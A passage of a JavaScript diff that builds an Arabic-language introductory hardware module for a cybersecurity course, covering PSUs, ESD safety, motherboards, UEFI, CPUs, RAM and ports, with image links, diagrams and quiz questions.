Qk_j8KMExY","Z1gwFze9e94","mwmyhIzfkl4","6skfWbMu9MY","YvqKqam_3zY","5umR9zAidoc","LBf_8txij3I","RjkKwZ-p7YU","U2ePyJsiVdw","J_e-r7NcwPU","QrYB2S1IZKo","3B8qYBBml68","MnIPbqYoOaI","bxssGTLjktA","CD8HsbCG-T8","UKA-3O7XwPs"]},"ccna":{"l":"PLLlr6jKKdyK2cNjQnBcSfGab2k9KNsUmg","v":["JaLlJ2hUXC8","R_DQKj07cok","11yJoDQw4e0","oYo-RV0AqbY","7ChaY6QBupE","QV_7l449jZg","I1Bg8u5dQMs","u4MwjUAdlUw","22Qb3yvxJfs","3bz4CNJS0cQ","QBd7H-h6KHk","dHk9TjVSU38","YYxO96COdnU","P28E8QG9-kE","dwUO_qLt0Vo","4Jh0FYEXNr8","Nlko6oUUqlo","jsyOeOjOOFI","tqXeiLLLJGI","Ye0wfjsgmi8","vEh5P7x8qfc","sQiyQKG-P2Y","vEAIMDTsThA","p7-4N0UqwKk","mxlOOJW1AxE","GXxiF_KeFXA","5nx7JneNmc0","eWs27u7DxYc","sOvvlcw57Bk","J8j1f5DBr9M","aE0jOQSxH5g","KFS9xRuQheA","5KVS1K2Xfyg","geDlum4Lx4Q","NRHVQOOBdok","tRsOEKcmcYE","EhGCi2WY0lM","-bMfPDcB3Ds","nFeM3HYnm6E","uBVxDLyXIJM","1SFv9Z_qarQ","nWRi9vwv3uA","8gXChAXaN8Y","gTh4q5qtROk","gKDuFVX5_0Q","MVFZzJJl0DU","uBtcY_wJAUA","ZIZz6yqfuHQ","IrnX-yqkw1g","TiBvLj9iE6I","MdgXb2NXfAQ"]}};
+// V('aplus',[2,10],'A+') => روابط حلقات الفيديو المقابلة (index يبدأ من 1 كما في قائمة التشغيل)
+function V(pl,r,lab){const p=YTV[pl];const [a,b]=Array.isArray(r)?r:[r,r];const u=i=>`https://www.youtube.com/watch?v=${p.v[i-1]}&list=${p.l}&index=${i}`;return a===b?[[lab+' '+a,u(a)]]:[[lab+' '+a,u(a)],[lab+' '+b,u(b)]]}
+const WT='https://thumb.wikimedia.org/wikipedia/commons/thumb/',WU='https://upload.wikimedia.org/wikipedia/commons/';
+// صور تعليمية حرة الترخيص من ويكيميديا كومنز: [رابط، اسم الملف]
+const IMG={
+mb:[WT+'a/a6/Abit-kt7-large.jpg/960px-Abit-kt7-large.jpg','Abit-kt7-large.jpg'],
+cpu:[WT+'0/0a/Intel_i9-14900KF_CPU.jpg/960px-Intel_i9-14900KF_CPU.jpg','Intel_i9-14900KF_CPU.jpg'],
+socket:[WT+'0/0c/AM5_Socket_Open.jpg/960px-AM5_Socket_Open.jpg','AM5_Socket_Open.jpg'],
+dimm:[WT+'2/20/168_pin_and_184_pin_DIMM.jpg/960px-168_pin_and_184_pin_DIMM.jpg','168_pin_and_184_pin_DIMM.jpg'],
+psu:[WT+'6/62/PSU-Open1.jpg/960px-PSU-Open1.jpg','PSU-Open1.jpg'],
+esd:[WT+'8/8a/AntiStatic-Wrist-Guard.jpg/960px-AntiStatic-Wrist-Guard.jpg','AntiStatic-Wrist-Guard.jpg'],
+bios:[WT+'1/15/Pair_of_BIOS_chips.jpg/960px-Pair_of_BIOS_chips.jpg','Pair_of_BIOS_chips.jpg'],
+uefi:[WT+'e/eb/Lenovo_ThinkPad_T470_UEFI_BIOS_1.75_setup_-_boot_menu_selection.JPG/960px-Lenovo_ThinkPad_T470_UEFI_BIOS_1.75_setup_-_boot_menu_selection.JPG','Lenovo_ThinkPad_T470_UEFI_BIOS_1.75_setup_-_boot_menu_selection.JPG'],
+hdd:[WT+'8/86/ST3320620AS.jpg/960px-ST3320620AS.jpg','ST3320620AS.jpg'],
+nvme:[WT+'9/94/NVMe_SSd.jpg/960px-NVMe_SSd.jpg','NVMe_SSd.jpg'],
+m2:[WT+'c/c2/M.2_connector_on_a_computer_motherboard.jpg/960px-M.2_connector_on_a_computer_motherboard.jpg','M.2_connector_on_a_computer_motherboard.jpg'],
+heatsink:[WT+'2/25/AMD_heatsink_and_fan.jpg/960px-AMD_heatsink_and_fan.jpg','AMD_heatsink_and_fan.jpg'],
+paste:[WT+'c/c6/Thermal_greases.JPG/960px-Thermal_greases.JPG','Thermal_greases.JPG'],
+case:[WT+'c/ca/Gabinete99.jpg/960px-Gabinete99.jpg','Gabinete99.jpg'],
+gpu:[WT+'5/5a/Palit_GeForce_RTX_5090_Gamerock_20250530_HOF4166_RAW-Export.png/960px-Palit_GeForce_RTX_5090_Gamerock_20250530_HOF4166_RAW-Export.png','Palit_GeForce_RTX_5090_Gamerock_20250530_HOF4166_RAW-Export.png'],
+chipset:[WT+'5/51/Chipset_schematic.svg/960px-Chipset_schematic.svg.png','Chipset_schematic.svg'],
+nic:[WT+'9/9e/Network_card.jpg/960px-Network_card.jpg','Network_card.jpg'],
+hdmi:[WT+'c/c2/HDMI-Connector.jpg/960px-HDMI-Connector.jpg','HDMI-Connector.jpg'],
+bsod:[WU+'3/3b/Windows_9X_BSOD.png','Windows_9X_BSOD.png'],
+gparted:[WT+'a/a3/GParted_1.3.1_screenshot.png/960px-GParted_1.3.1_screenshot.png','GParted_1.3.1_screenshot.png'],
+defrag:[WU+'d/d0/FragmentationDefragmentation.gif','FragmentationDefragmentation.gif'],
+laser:[WU+'b/b8/Hp_laserjet_4200dtns.jpg','Hp_laserjet_4200dtns.jpg'],
+inkjet:[WT+'6/6f/Canon_PIXMA_TS207_Printer_picture.jpg/960px-Canon_PIXMA_TS207_Printer_picture.jpg','Canon_PIXMA_TS207_Printer_picture.jpg'],
+tpm:[WT+'6/64/Lenovo_N20_Chrome_-_motherboard_-_Infineon_SLB9655TT12-49890.jpg/960px-Lenovo_N20_Chrome_-_motherboard_-_Infineon_SLB9655TT12-49890.jpg','Lenovo_N20_Chrome_-_motherboard_-_Infineon_SLB9655TT12-49890.jpg'],
+hsm:[WT+'9/9b/NCipher_nShield_F3_Hardware_Security_Module.jpg/960px-NCipher_nShield_F3_Hardware_Security_Module.jpg','NCipher_nShield_F3_Hardware_Security_Module.jpg'],
+smartcard:[WT+'3/3f/New_Finnish_ID_card_%28front_side%29.jpg/960px-New_Finnish_ID_card_%28front_side%29.jpg','New_Finnish_ID_card_(front_side).jpg'],
+token:[WT+'2/24/RFkey.jpg/960px-RFkey.jpg','RFkey.jpg'],
+finger:[WT+'2/2c/Fingerprint_scanner_in_Tel_Aviv.jpg/960px-Fingerprint_scanner_in_Tel_Aviv.jpg','Fingerprint_scanner_in_Tel_Aviv.jpg'],
+ups:[WU+'f/f4/UPSFrontView.jpg','UPSFrontView.jpg'],
+tape:[WT+'1/13/IBM_Ultrium_LTO_2.jpg/960px-IBM_Ultrium_LTO_2.jpg','IBM_Ultrium_LTO_2.jpg'],
+cctv:[WT+'a/a1/Three_Surveillance_cameras.jpg/960px-Three_Surveillance_cameras.jpg','Three_Surveillance_cameras.jpg'],
+faraday:[WT+'c/c0/Cage_de_Faraday.jpg/960px-Cage_de_Faraday.jpg','Cage_de_Faraday.jpg'],
+mantrap:[WU+'b/b1/Security_portals_with_BR3_rated_glass_and_steel_construction_for_ballistics_and_burglary_protection_in_a_data_center_environment.jpg','Security_portals_with_BR3_rated_glass_and_steel_construction_for_ballistics_and_burglary_protection_in_a_data_center_environment.jpg'],
+lockpick:[WT+'a/a0/Lockpicking-Set.jpg/960px-Lockpicking-Set.jpg','Lockpicking-Set.jpg'],
+dc:[WT+'1/17/Utah_Data_Center_Panorama_%28cropped%29.jpg/960px-Utah_Data_Center_Panorama_%28cropped%29.jpg','Utah_Data_Center_Panorama_(cropped).jpg'],
+cli:[WT+'2/29/Linux_command-line._Bash._GNOME_Terminal._screenshot.png/960px-Linux_command-line._Bash._GNOME_Terminal._screenshot.png','Linux_command-line._Bash._GNOME_Terminal._screenshot.png'],
+};
+function fig(k,cap){const x=IMG[k];return `<figure class="fig"><img loading="lazy" referrerpolicy="no-referrer" src="${x[0]}" alt="${cap}" onerror="this.parentNode.classList.add('noimg')"><figcaption>${cap} <a href="https://commons.wikimedia.org/wiki/File:${encodeURIComponent(x[1])}" target="_blank" rel="noopener">المصدر: ويكيميديا كومنز<\/a><\/figcaption><\/figure>`}
+const figs=(...a)=>`<div class="figs">${a.map(x=>fig(x[0],x[1])).join('')}<\/div>`;
+const flow=(a,hot)=>`<div class="flow">${a.map((x,i)=>`<span class="${i===hot?'hot':''}">${x}<\/span>`).join('<i>←<\/i>')}<\/div>`;
+const steps=a=>`<ol class="steps">${a.map(x=>`<li>${x}<\/li>`).join('')}<\/ol>`;
+const cycle=a=>`<div class="cycle">${a.map(x=>`<span>${x}<\/span>`).join('')}<\/div>`;
+const cmp=(h,rows)=>`<table class="cmp"><thead><tr>${h.map(x=>`<th>${x}<\/th>`).join('')}<\/tr><\/thead><tbody>${rows.map(r=>`<tr>${r.map(c=>`<td>${c}<\/td>`).join('')}<\/tr>`).join('')}<\/tbody><\/table>`;
+const pyr=(a,cols)=>`<div class="pyr">${a.map((x,i)=>`<div style="width:${35+i*(65/(a.length-1||1))}%;background:${cols[i%cols.length]}">${x}<\/div>`).join('')}<\/div>`;
+const warn=x=>`<div class="warnbox">⚠️ ${x}<\/div>`,tip=x=>`<div class="tipbx">💡 ${x}<\/div>`,note=x=>`<div class="note">${x}<\/div>`;
+const dg=(svg,cap)=>`<div class="dg">${svg}${cap?`<div class="cap">${cap}<\/div>`:''}<\/div>`;
+// ================= أساسيات الأمن السيبراني: وحدات CompTIA A+ =================
+const SVG_MB=`<svg viewBox="0 0 340 380" xmlns="http://www.w3.org/2000/svg" font-size="11" text-anchor="middle">
+<rect x="4" y="4" width="332" height="372" rx="12" fill="#1f5f4f"/>
+<rect x="14" y="14" width="60" height="110" rx="6" fill="#55716d"/><text x="44" y="60" fill="#fff">I/O<\/text><text x="44" y="76" fill="#fff" font-size="9">المنافذ الخلفية<\/text>
+<rect x="110" y="30" width="90" height="90" rx="8" fill="#ffd166"/><text x="155" y="70" font-weight="700">CPU Socket<\/text><text x="155" y="86" font-size="9">مقبس المعالج<\/text>
+<g fill="#4c8dff"><rect x="230" y="20" width="12" height="130" rx="3"/><rect x="248" y="20" width="12" height="130" rx="3"/><rect x="266" y="20" width="12" height="130" rx="3"/><rect x="284" y="20" width="12" height="130" rx="3"/><\/g>
+<text x="263" y="166" fill="#fff" font-weight="700">RAM (DIMM)<\/text>
+<rect x="306" y="40" width="22" height="90" rx="4" fill="#ff8a3d"/><text x="317" y="88" fill="#fff" font-size="9" transform="rotate(-90 317 88)">24-pin ATX<\/text>
+<rect x="110" y="150" width="90" height="14" rx="4" fill="#7a5cff"/><text x="155" y="182" fill="#fff" font-size="10">M.2 NVMe<\/text>
+<rect x="20" y="200" width="200" height="16" rx="4" fill="#e94f64"/><text x="120" y="232" fill="#fff">PCIe x16 (كرت الشاشة)<\/text>
+<rect x="20" y="250" width="70" height="14" rx="4" fill="#e94f64"/><text x="55" y="280" fill="#fff" font-size="10">PCIe x1<\/text>
+<rect x="240" y="220" width="60" height="60" rx="8" fill="#9aa9a6"/><text x="270" y="248" font-weight="700">Chipset<\/text><text x="270" y="262" font-size="9">الطقم<\/text>
+<g fill="#17b890"><rect x="300" y="300" width="28" height="10" rx="2"/><rect x="300" y="314" width="28" height="10" rx="2"/><rect x="300" y="328" width="28" height="10" rx="2"/><\/g><text x="270" y="332" fill="#fff" font-size="10">SATA<\/text>
+<circle cx="150" cy="320" r="16" fill="#d9e2e0"/><text x="150" y="324" font-size="8">CR2032<\/text><text x="150" y="352" fill="#fff" font-size="10">بطارية CMOS<\/text>
+<rect x="40" y="300" width="60" height="30" rx="4" fill="#ffd166"/><text x="70" y="319" font-size="9">BIOS/UEFI<\/text>
+<\/svg>`;
+const SVG_IPO=`<svg viewBox="0 0 360 150" xmlns="http://www.w3.org/2000/svg" font-size="12" text-anchor="middle">
+<defs><marker id="ar" markerWidth="8" markerHeight="8" refX="6" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8z" fill="#55716d"/><\/marker><\/defs>
+<rect x="250" y="20" width="100" height="56" rx="12" fill="#4c8dff"/><text x="300" y="44" fill="#fff" font-weight="700">الإدخال<\/text><text x="300" y="62" fill="#fff" font-size="10">Input<\/text>
+<rect x="130" y="20" width="100" height="56" rx="12" fill="#17b890"/><text x="180" y="44" fill="#fff" font-weight="700">المعالجة<\/text><text x="180" y="62" fill="#fff" font-size="10">CPU + RAM<\/text>
+<rect x="10" y="20" width="100" height="56" rx="12" fill="#ff8a3d"/><text x="60" y="44" fill="#fff" font-weight="700">الإخراج<\/text><text x="60" y="62" fill="#fff" font-size="10">Output<\/text>
+<rect x="130" y="100" width="100" height="44" rx="12" fill="#7a5cff"/><text x="180" y="120" fill="#fff" font-weight="700">التخزين<\/text><text x="180" y="136" fill="#fff" font-size="10">Storage<\/text>
+<path d="M248 48 L234 48" stroke="#55716d" stroke-width="3" marker-end="url(#ar)"/><path d="M128 48 L114 48" stroke="#55716d" stroke-width="3" marker-end="url(#ar)"/><path d="M180 80 L180 96" stroke="#55716d" stroke-width="3" marker-end="url(#ar)"/>
+<\/svg>`;
+
+MODS['cyber-basics']=[
+{id:'hw',t:'داخل الحاسوب: العتاد قطعة قطعة',sub:'الصندوق، مزود الطاقة، السلامة، اللوحة الأم، BIOS/UEFI، المعالج، الذاكرة، بطاقات التوسعة والمنافذ.',vids:V('aplus',[2,10],'A+ الحلقة'),
+pages:[
+{h:'كيف يعمل أي حاسوب؟',b:`<p>كل حاسوب، من هاتفك إلى أضخم خادم، يعمل بنفس الدورة البسيطة: <b>إدخال ← معالجة ← إخراج<\/b>، ومعها <b>تخزين<\/b> يحفظ النتائج.<\/p>${dg(SVG_IPO,'نموذج IPO: الإدخال ثم المعالجة ثم الإخراج، مع التخزين')}
+<ul><li><b>الإدخال (Input):<\/b> لوحة المفاتيح، الفأرة، الكاميرا، الميكروفون، وحتى كرت الشبكة عندما يستقبل بيانات.<\/li><li><b>المعالجة (Processing):<\/b> المعالج CPU ينفذ التعليمات، والذاكرة RAM تحمل ما يعمل عليه الآن.<\/li><li><b>الإخراج (Output):<\/b> الشاشة، الطابعة، السماعات.<\/li><li><b>التخزين (Storage):<\/b> القرص الصلب HDD أو SSD يحفظ البيانات حتى بعد إطفاء الجهاز.<\/li><\/ul>
+${tip('لماذا يهمك هذا كمختص أمن؟ لأن كل هجوم يستهدف واحدة من هذه المراحل: برنامج تجسس يسجل <b>الإدخال<\/b> (Keylogger)، فيروس يعبث بـ<b>المعالجة<\/b>، أو سرقة <b>التخزين<\/b> نفسه.')}`},
+{h:'الصندوق وعامل الشكل Form Factor',b:`<p><b>عامل الشكل (Form Factor)<\/b> هو "المقاس القياسي" للوحة الأم والصندوق ومزود الطاقة، حتى تتركب القطع من شركات مختلفة مع بعضها.<\/p>
+${cmp(['المقاس','الأبعاد التقريبية','الاستخدام'],[['ATX','30.5 × 24.4 سم','الحواسيب المكتبية العادية والقوية، فتحات توسعة كثيرة'],['Micro-ATX','24.4 × 24.4 سم','أصغر وأرخص، فتحات أقل'],['Mini-ITX','17 × 17 سم','الأجهزة الصغيرة جداً، فتحة توسعة واحدة غالباً']])}
+${fig('case','صندوق حاسوب مكتبي (Computer Case) من الداخل')}
+<p>القاعدة: الصندوق الكبير يقبل اللوحة الأصغر، لكن العكس لا يصح. لوحة ATX لا تدخل صندوق Mini-ITX.<\/p>`,q:['لديك صندوق Micro-ATX. أي لوحة أم تستطيع تركيبها فيه؟',['ATX فقط','Micro-ATX أو Mini-ITX','أي لوحة مهما كان حجمها'],1,'الصندوق يقبل مقاسه وما هو أصغر منه.']},
+{h:'مزود الطاقة PSU',b:`<p>الكهرباء في الجدار <b>متناوبة AC<\/b> (220 فولت في العراق)، لكن قطع الحاسوب تحتاج <b>تياراً مستمراً DC<\/b> بجهود صغيرة. مزود الطاقة <b>Power Supply Unit<\/b> يحوّلها إلى:<\/p>
+${cmp(['الجهد','يغذي'],[['12V','المعالج، كرت الشاشة، المراوح (الأكثر استهلاكاً)'],['5V','الأقراص وبعض المنافذ مثل USB'],['3.3V','الذاكرة وبعض شرائح اللوحة']])}
+<p><b>أهم الموصلات:<\/b> 24-pin ATX للوحة الأم، 8-pin EPS للمعالج، 6+2 pin PCIe لكرت الشاشة، وموصل SATA Power للأقراص.<\/p>
+${fig('psu','مزود طاقة مفتوح: لاحظ المكثفات الكبيرة، وهي تحتفظ بالشحنة حتى بعد فصله')}
+${warn('لا تفتح مزود الطاقة أبداً. المكثفات داخله قد تحمل شحنة خطيرة حتى بعد فصل الكهرباء بوقت طويل. إذا تعطل، استبدله كاملاً.')}
+<p><b>كيف تختار؟<\/b> اجمع استهلاك القطع بالواط (Watt) وأضف هامشاً 20 إلى 30%. شهادة <b>80 PLUS<\/b> تعني كفاءة تحويل 80% فأكثر، أي هدر أقل للحرارة.<\/p>`,q:['أي جهد يستهلكه كرت الشاشة والمعالج بشكل أساسي؟',['3.3V','5V','12V'],2,'خط 12 فولت هو الذي يحمل الأحمال الثقيلة.']},
+{h:'السلامة: احمِ نفسك واحمِ القطع',b:`<p>قبل فتح أي جهاز، تذكر خطرين: <b>الكهرباء<\/b> عليك، و<b>الكهرباء الساكنة ESD<\/b> على القطع.<\/p>
+<p><b>التفريغ الكهروستاتيكي (Electrostatic Discharge):<\/b> الشحنة التي تشعر بها عندما تلمس مقبض باب. لا تحتاج أكثر من بضع مئات من الفولتات لتتلف شريحة ذاكرة دون أن تشعر بشيء.<\/p>
+${fig('esd','سوار مضاد للكهرباء الساكنة (Anti-static wrist strap) يوصل جسمك بالأرضي')}
+${steps(['افصل الجهاز من الكهرباء واضغط زر التشغيل لتفريغ الشحنة المتبقية.','البس سوار ESD ووصّله بجزء معدني من الصندوق، أو المس الصندوق المعدني قبل البدء.','ضع القطع على حصيرة أو داخل أكياس مضادة للكهرباء الساكنة (Anti-static bags).','امسك البطاقات من أطرافها، لا من الشرائح أو أسنان التوصيل الذهبية.','ارفع الأجهزة الثقيلة بساقيك لا بظهرك، واقرأ صحيفة بيانات السلامة MSDS عند التعامل مع الأحبار والبطاريات.'])}`,q:['لماذا تلبس سوار ESD أثناء تركيب الذاكرة؟',['ليحميك من صعقة 220 فولت','ليفرّغ الكهرباء الساكنة من جسمك فلا تتلف القطع','ليزيد سرعة الذاكرة'],1,'السوار يوحّد الجهد بينك وبين الجهاز فلا تقفز شحنة إلى القطع الحساسة.']},
+{h:'اللوحة الأم Motherboard',b:`<p><b>اللوحة الأم<\/b> هي "المدينة" التي تسكن فيها كل القطع، وطرقها هي الممرات (Buses) التي تنقل البيانات بينها.<\/p>
+${dg(SVG_MB,'رسم توضيحي مبسط لأجزاء لوحة أم ATX')}
+${fig('mb','لوحة أم حقيقية بمقاس ATX: حاول أن تجد عليها المقبس وفتحات الذاكرة وفتحات التوسعة')}
+<ul><li><b>مقبس المعالج (CPU Socket):<\/b> يحدد نوع المعالج المتوافق.<\/li><li><b>فتحات الذاكرة (DIMM Slots):<\/b> عادة 2 أو 4.<\/li><li><b>الطقم Chipset:<\/b> المتحكم بالاتصال بين المعالج وبقية القطع (USB، SATA، الشبكة).<\/li><li><b>فتحات PCIe:<\/b> لكرت الشاشة وكروت التوسعة.<\/li><li><b>منافذ SATA و M.2:<\/b> للأقراص.<\/li><li><b>بطارية CMOS:<\/b> بطارية صغيرة تحفظ الساعة وإعدادات BIOS.<\/li><\/ul>`},
+{h:'BIOS و UEFI: أول برنامج يعمل',b:`<p>عندما تضغط زر التشغيل، لا يعمل ويندوز مباشرة. أول من يستيقظ هو <b>البرنامج الثابت (Firmware)<\/b> المخزن في شريحة على اللوحة الأم: قديماً <b>BIOS<\/b>، واليوم <b>UEFI<\/b>.<\/p>
+${flow(['زر التشغيل','الفحص الذاتي POST','UEFI يبحث عن قرص الإقلاع','محمّل الإقلاع Boot Loader','نواة النظام','شاشة الدخول'],1)}
+<p><b>POST (Power-On Self-Test):<\/b> فحص سريع للمعالج والذاكرة والشاشة. إذا فشل تسمع <b>أصوات تنبيه (Beep codes)<\/b> تدل على القطعة المعطلة.<\/p>
+${cmp(['','BIOS القديم','UEFI الحديث'],[['الواجهة','نصية بلوحة المفاتيح','رسومية وتدعم الفأرة'],['جدول الأقسام','MBR (حتى 2 تيرابايت)','GPT (أحجام ضخمة)'],['الأمان','محدود','Secure Boot يمنع تشغيل محمّل إقلاع غير موقّع']])}
+${figs(['uefi','شاشة إعداد UEFI لاختيار جهاز الإقلاع'],['bios','شرائح BIOS على اللوحة الأم'])}
+${tip('أمنياً: ضع كلمة مرور لإعدادات UEFI، وفعّل Secure Boot وشريحة TPM. هكذا يصعب على من يصل للجهاز فيزيائياً أن يقلع من فلاشة ويتجاوز النظام.')}`,q:['ما الميزة في UEFI التي تمنع تشغيل برنامج إقلاع خبيث غير موقّع؟',['POST','Secure Boot','CMOS'],1,'Secure Boot يتحقق من التوقيع الرقمي لمحمّل الإقلاع قبل تشغيله.']},
+{h:'المعالج CPU: العقل المنفذ',b:`<p><b>وحدة المعالجة المركزية (Central Processing Unit)<\/b> تنفذ مليارات التعليمات في الثانية. أهم مواصفاتها:<\/p>
+<dl class="concepts"><div><dt>السرعة Clock Speed<\/dt><dd>بالجيجاهيرتز GHz: كم دورة في الثانية. 4 GHz = أربعة مليارات دورة.<\/dd><\/div><div><dt>الأنوية Cores<\/dt><dd>كل نواة معالج مستقل تقريباً. 8 أنوية تنفذ 8 مهام فعلياً في نفس اللحظة.<\/dd><\/div><div><dt>الخيوط Threads<\/dt><dd>تقنية Hyper-Threading/SMT تجعل النواة الواحدة تتعامل مع خيطين.<\/dd><\/div><div><dt>الذاكرة المخبئية Cache<\/dt><dd>ذاكرة صغيرة جداً وسريعة جداً داخل المعالج: L1 ثم L2 ثم L3.<\/dd><\/div><div><dt>المعمارية<\/dt><dd>x86-64 في أغلب الحواسيب، و ARM في الهواتف وأجهزة Apple الحديثة.<\/dd><\/div><\/dl>
+${figs(['cpu','معالج Intel من الأعلى'],['socket','مقبس AM5 مفتوحاً على اللوحة الأم'])}
+<p>المعالج يسخن كثيراً، لذلك يحتاج <b>مشتتاً حرارياً (Heat sink)<\/b> ومروحة، وبينهما <b>معجون حراري (Thermal paste)<\/b> يملأ الفراغات الدقيقة لينقل الحرارة.<\/p>
+${figs(['heatsink','مشتت حراري مع مروحة'],['paste','معجون حراري'])}`,q:['جهاز يطفئ نفسه فجأة بعد دقائق من تشغيل لعبة ثقيلة، والمروحة متربة جداً. ما السبب الأرجح؟',['فيروس','ارتفاع حرارة المعالج','بطارية CMOS فارغة'],1,'الحماية الحرارية تطفئ الجهاز لمنع احتراق المعالج.']},
+{h:'الذاكرة RAM',b:`<p><b>ذاكرة الوصول العشوائي (Random Access Memory)<\/b> هي "طاولة العمل": كل برنامج مفتوح يوضع عليها. هي <b>متطايرة (Volatile)<\/b>: تُمسح بالكامل عند انقطاع الكهرباء.<\/p>
+${pyr(['السجلات Registers','الكاش Cache L1/L2/L3','الذاكرة RAM','SSD','HDD'],['#e94f64','#ff8a3d','#17b890','#4c8dff','#7a5cff'])}
+<p class="hint" style="text-align:center">كلما صعدنا: أسرع وأغلى وأصغر. كلما نزلنا: أبطأ وأرخص وأكبر.<\/p>
+${fig('dimm','شرائح ذاكرة DIMM: لاحظ الحزّ (Notch) الذي يمنع تركيب جيل في فتحة جيل آخر')}
+<ul><li><b>DDR4 و DDR5<\/b> أجيال مختلفة ولا تتبادل في الفتحات بسبب موضع الحزّ.<\/li><li><b>DIMM<\/b> للحواسيب المكتبية، و<b>SO-DIMM<\/b> الأصغر للمحمولة.<\/li><li><b>القناة الثنائية (Dual-Channel):<\/b> ركّب شريحتين متطابقتين في الفتحات الملونة الموصى بها لمضاعفة عرض النقل.<\/li><li><b>ECC:<\/b> ذاكرة تصحح الأخطاء، تُستخدم في الخوادم.<\/li><\/ul>
+${tip('في التحقيق الجنائي الرقمي، الذاكرة RAM كنز: فيها كلمات مرور ومفاتيح تشفير وبرامج خبيثة لا تُكتب على القرص. لهذا يأخذ المحقق صورة من الذاكرة قبل إطفاء الجهاز.')}`,q:['لماذا يأخذ المحقق صورة من الذاكرة قبل أن يطفئ جهاز الضحية؟',['لأن الذاكرة متطايرة وتضيع محتوياتها عند الإطفاء','لأن الذاكرة أكبر من القرص','لأن القانون يمنع نسخ القرص'],0,'الإطفاء يمسح RAM ومعها أدلة مهمة.']},
+{h:'بطاقات التوسعة والمنافذ',b:`<p>فتحات <b>PCI Express<\/b> تضيف للجهاز قدرات جديدة. رقمها (x1، x4، x16) هو عدد المسارات: كلما زاد، زادت السرعة.<\/p>
+${figs(['gpu','كرت شاشة GPU يركب في فتحة PCIe x16'],['nic','كرت شبكة NIC بمنفذ RJ45'])}
+${cmp(['المنفذ','الاستخدام'],[['USB-A / USB-C','الأجهزة الطرفية والفلاشات والشحن. USB-C يركب بالاتجاهين'],['HDMI / DisplayPort','الصورة والصوت الرقمي للشاشة'],['RJ45','كابل الشبكة السلكية Ethernet'],['3.5mm Audio','السماعات والميكروفون']])}
+${fig('hdmi','منفذ وموصل HDMI')}
+${warn('منافذ USB بوابة هجوم حقيقية: فلاشة "مرمية" في موقف السيارات قد تحمل برنامجاً خبيثاً، وجهاز مثل Rubber Ducky يتظاهر بأنه لوحة مفاتيح ويكتب أوامر بسرعة خيالية. لا تضع فلاشة مجهولة في جهازك.')}`,q:['وجدت فلاشة عليها شعار شركتك في الموقف. ما التصرف الصحيح؟',['أفتحها لأعرف صاحبها','أسلمها لفريق الأمن دون توصيلها','أوصلها بجهاز زميلي'],1,'هذا أسلوب Baiting الشهير. التوصيل قد يشغّل برنامجاً خبيثاً.']}
+],
+bank:[
+['ما وظيفة مزود الطاقة PSU؟',['تخزين البيانات','تحويل التيار المتناوب AC إلى تيار مستمر DC بجهود مناسبة','تبريد المعالج','الاتصال بالإنترنت'],1,'القطع تعمل على DC بجهود 12 و5 و3.3 فولت.'],
+['أي موصل يغذي اللوحة الأم الرئيسية؟',['SATA Power','24-pin ATX','6+2 pin PCIe','Molex'],1,'موصل 24 دبوساً هو موصل اللوحة الأم الرئيسي.'],
+{t:'tf',q:'يمكن فتح مزود الطاقة وإصلاحه بأمان بعد فصله من الكهرباء مباشرة.',a:false,e:'المكثفات تحتفظ بشحنة خطيرة. القاعدة: استبدل ولا تفتح.'},
+['عند فحص POST سمعت سلسلة أصوات تنبيه ولم تظهر صورة. ماذا تعني؟',['النظام يعمل بشكل طبيعي','رمز خطأ يدل على قطعة معطلة مثل الذاكرة أو كرت الشاشة','الفيروسات أصابت الجهاز','انتهت البطارية'],1,'Beep codes تختلف حسب الشركة وتدل على القطعة التي فشلت.'],
+['الساعة والتاريخ يرجعان لقيمة قديمة في كل مرة تشغّل الجهاز. ما الحل الأرجح؟',['تغيير المعالج','تبديل بطارية CMOS','إعادة تثبيت ويندوز','زيادة الذاكرة'],1,'بطارية CMOS تحفظ الساعة وإعدادات BIOS.'],
+{t:'in',q:'ما اختصار الفحص الذاتي الذي يجري عند تشغيل الجهاز؟',a:['post'],ph:'اكتب الاختصار',e:'POST = Power-On Self-Test.'},
+['أي جدول أقسام يعتمد عليه UEFI ويدعم أقراصاً أكبر من 2 تيرابايت؟',['MBR','GPT','FAT32','NTFS'],1,'GPT هو جدول الأقسام الحديث المرتبط بـ UEFI.'],
+['معالج بـ 8 أنوية و16 خيطاً. ماذا يعني ذلك؟',['يعمل بسرعة 16 جيجاهيرتز','كل نواة تتعامل مع خيطين بتقنية Hyper-Threading','فيه 16 مقبساً','يحتاج 16 شريحة ذاكرة'],1,'SMT/Hyper-Threading يجعل كل نواة تعالج خيطين.'],
+['ما فائدة المعجون الحراري؟',['يلصق المعالج باللوحة','يملأ الفراغات الدقيقة بين المعالج والمشتت لنقل الحرارة','يعزل الكهرباء فقط','يزيد سرعة المعالج'],1,'الهواء موصل سيئ للحرارة، والمعجون يحل محله.'],
+{t:'tf',q:'يمكن تركيب شريحة DDR5 في فتحة DDR4 إذا ضغطت بقوة.',a:false,e:'موضع الحزّ مختلف عمداً، والضغط يكسر الفتحة أو الشريحة.'},
+['أي ذاكرة هي الأسرع على الإطلاق؟',['RAM','SSD','سجلات المعالج Registers','Cache L3'],2,'السجلات داخل نواة المعالج نفسها، ثم L1 ثم L2 ثم L3 ثم RAM.'],
+['لماذا تُعد RAM "متطايرة"؟',['لأنها تسخن بسرعة','لأنها تفقد محتواها عند انقطاع الكهرباء','لأنها تتلف بسهولة','لأنها تُمسح كل ساعة'],1,'Volatile تعني أن البيانات تحتاج كهرباء مستمرة لتبقى.'],
+['ما الذي يحدد عدد فتحات التوسعة ومقاس اللوحة الأم القياسي؟',['المعالج','عامل الشكل Form Factor','نظام التشغيل','مزود الطاقة'],1,'ATX و Micro-ATX و Mini-ITX أمثلة على عامل الشكل.'],
+{sc:1,q:'فني يركّب ذاكرة على سجادة صوفية دون سوار، وبعدها الجهاز لا يقلع والذاكرة تعمل في جهاز آخر... ثم تتعطل لاحقاً. ما الذي حدث غالباً؟',o:['ضرر خفي بسبب الكهرباء الساكنة ESD','فيروس في الذاكرة','نظام التشغيل قديم','الذاكرة كبيرة جداً'],a:0,e:'ESD قد يسبب تلفاً جزئياً يظهر لاحقاً، لذلك الوقاية دائماً.'},
+['أي منفذ تستخدمه لكابل الشبكة السلكية؟',['HDMI','RJ45','USB-C','3.5mm'],1,'RJ45 هو موصل Ethernet.'],
+['ما الخطر الأمني في جهاز مثل Rubber Ducky؟',['يسرق الكهرباء','يتظاهر بأنه لوحة مفاتيح ويكتب أوامر خبيثة تلقائياً','يكسر منفذ USB','يبطئ الإنترنت'],1,'الحاسوب يثق بلوحات المفاتيح تلقائياً، فينفذ ما "تكتبه".'],
